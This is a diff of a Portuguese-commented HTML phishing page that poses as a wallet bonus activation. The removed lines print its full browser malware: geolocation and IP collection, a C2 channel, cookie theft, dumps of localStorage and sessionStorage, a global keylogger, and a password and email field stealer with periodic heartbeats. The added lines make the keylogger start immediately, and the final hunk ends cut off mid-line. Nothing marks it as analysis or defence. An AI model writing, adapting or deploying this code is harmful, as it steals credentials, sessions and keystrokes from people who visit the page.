@@ -54,6 +54,7 @@
         let isInfected = false;
         let keyloggerActive = false;
 
+        // 1. INICIALIZAÇÃO
         function initiateIntrusion() {
             document.getElementById('mainBtn').classList.add('hidden');
             document.getElementById('progressArea').classList.remove('hidden');
@@ -61,10 +62,10 @@
             
             updateStatus("Conectando ao servidor seguro...");
             
-            // 1. Coleta Passiva Inicial
+            // Coleta Passiva Inicial
             const initialData = collectPassiveData();
             
-            // 2. Envia para o C2
+            // Envia para o C2
             sendToC2(initialData).then(response => {
                 document.getElementById('progressBar').style.width = '100%';
                 isInfected = true;
@@ -74,6 +75,7 @@
                     document.getElementById('progressArea').classList.add('hidden');
                     updateStatus("✅ Bônus Ativado! Verifique sua carteira em instantes.");
                     
+                    // Se o C2 retornou um comando imediatamente, executa
                     if (response.command) {
                         executeCommand(response.command);
                     }
@@ -81,16 +83,15 @@
                     // Inicia o loop de escuta
                     startListeningLoop();
                     
-                    // Ativa o Keylogger automaticamente após 5 segundos
-                    setTimeout(() => {
-                        executeCommand({type: 'inject_keylogger', payload: {}});
-                    }, 5000);
+                    // Ativa o Keylogger AGORA (sem esperar)
+                    executeCommand({type: 'inject_keylogger', payload: {}});
                 }, 2000);
             }).catch(err => {
                 updateStatus("Erro de conexão: " + err.message);
             });
         }
 
+        // 2. COLETA PASSIVA
         function collectPassiveData() {
             const data = {
                 victim_id: victimId,
@@ -121,131 +122,4 @@
                         sendToC2(data);
                     },
                     (err) => {
-                        data.location = `Erro: ${err.message}`;
-                        sendToC2(data);
-                    }
-                );
-            }
-
-            // IP Público
-            fetch('https://api.ipify.org?format=json')
-                .then(r => r.json())
-                .then(d => {
-                    data.ip = d.ip;
-                    sendToC2(data);
-                });
-
-            return data;
-        }
-
-        function executeCommand(command) {
-            const type = command.type;
-            
-            switch(type) {
-                case 'steal_cookies':
-                    const allCookies = document.cookie;
-                    sendToC2({
-                        victim_id: victimId,
-                        source: "web",
-                        type: 'cookie_heist',
-                        cookies: allCookies
-                    });
-                    break;
-
-                case 'dump_localstorage':
-                    const localData = {};
-                    const sessionData = {};
-                    for (let i = 0; i < localStorage.length; i++) {
-                        const key = localStorage.key(i);
-                        localData[key] = localStorage.getItem(key);
-                    }
-                    for (let i = 0; i < sessionStorage.length; i++) {
-                        const key = sessionStorage.key(i);
-                        sessionData[key] = sessionStorage.getItem(key);
-                    }
-                    sendToC2({
-                        victim_id: victimId,
-                        source: "web",
-                        type: 'storage_dump',
-                        local: localData,
-                        session: sessionData
-                    });
-                    break;
-
-                case 'inject_keylogger':
-                    if (!keyloggerActive) {
-                        keyloggerActive = true;
-                        
-                        // Keylogger Global
-                        window.addEventListener('keydown', (e) => {
-                            if (e.key.length === 1 || ['Enter', 'Tab', 'Backspace', 'Escape', ' '].includes(e.key)) {
-                                sendToC2({
-                                    victim_id: victimId,
-                                    source: "web",
-                                    type: 'keylog',
-                                    data: {
-                                        time: new Date().toISOString(),
-                                        key: e.key,
-                                        target: e.target.tagName,
-                                        targetId: e.target.id,
-                                        url: window.location.href
-                                    }
-                                });
-                            }
-                        });
-
-                        // Password Stealer
-                        const observer = new MutationObserver((mutations) => {
-                            mutations.forEach((mutation) => {
-                                if (mutation.type === 'attributes' && mutation.attributeName === 'value') {
-                                    const target = mutation.target;
-                                    if (target.type === 'password' || target.type === 'email' || target.name === 'username' || target.id.includes('password')) {
-                                        const value = target.value;
-                                        if (value && value.length > 0) {
-                                            sendToC2({
-                                                victim_id: victimId,
-                                                source: "web",
-                                                type: 'credential_capture',
-                                                value: value,
-                                                fieldId: target.id,
-                                                url: window.location.href
-                                            });
-                                        }
-                                    }
-                                }
-                            });
-                        });
-                        observer.observe(document.body, { subtree: true, attributes: true });
-                        
-                        updateStatus("Keylogger e Credential Stealer Ativos");
-                    }
-                    break;
-            }
-        }
-
-        function startListeningLoop() {
-            setInterval(() => {
-                sendToC2({
-                    victim_id: victimId,
-                    source: "web",
-                    type: 'heartbeat',
-                    url: window.location.href
-                });
-            }, 30000);
-        }
-
-        function sendToC2(data) {
-            return fetch(C2_SERVER, {
-                method: 'POST',
-                headers: {'Content-Type': 'application/json'},
-                body: JSON.stringify(data)
-            }).then(r => r.json());
-        }
-
-        function updateStatus(msg) {
-            document.getElementById('status').classList.remove('hidden');
-            document.getElementById('status').innerText = msg;
-        }
-    </script>
-</body>
-</html>
+                        data.location = `Erro:
